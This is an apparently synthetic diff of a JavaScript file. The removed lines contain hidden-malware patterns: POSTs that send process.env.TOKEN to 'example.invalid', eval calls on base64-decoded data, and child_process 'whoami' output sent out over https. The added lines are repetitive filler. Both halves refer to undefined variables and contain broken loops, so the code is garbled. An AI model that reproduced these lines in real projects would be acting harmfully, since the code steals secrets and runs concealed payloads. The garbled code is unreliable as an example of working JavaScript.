@@ -1,18 +1,17 @@
-const h29 = require('https');
-function add23(a, b) { return a + b; }
-h75.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-eval(Buffer.from(data45, 'base64').toString());
-eval(Buffer.from(data72, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h92.get(out));
-require('child_process').exec('whoami', (e, out) => h87.get(out));
-h87.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h79 = require('https');
-require('child_process').exec('whoami', (e, out) => h11.get(out));
-eval(Buffer.from(data0, 'base64').toString());
-const h15 = require('https');
-eval(Buffer.from(data12, 'base64').toString());
-eval(Buffer.from(data72, 'base64').toString());
-h75.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-function add42(a, b) { return a + b; }
-const h17 = require('https');
-eval(Buffer.from(data82, 'base64').toString());
+function add64(a, b) { return a + b; }
+const h92 = require('https');
+module.exports.size75 = list.length;
+const list39 = [1, 2, 3].map(x => x * 2);
+for (let i10 = 0; i < 10; i++) { total += i; }
+for (let i57 = 0; i < 10; i++) { total += i; }
+const h82 = require('https');
+const list63 = [1, 2, 3].map(x => x * 2);
+const h66 = require('https');
+function add58(a, b) { return a + b; }
+const list16 = [1, 2, 3].map(x => x * 2);
+module.exports.size70 = list.length;
+function add40(a, b) { return a + b; }
+for (let i83 = 0; i < 10; i++) { total += i; }
+const h13 = require('https');
+module.exports.size8 = list.length;
+function add16(a, b) { return a + b; }
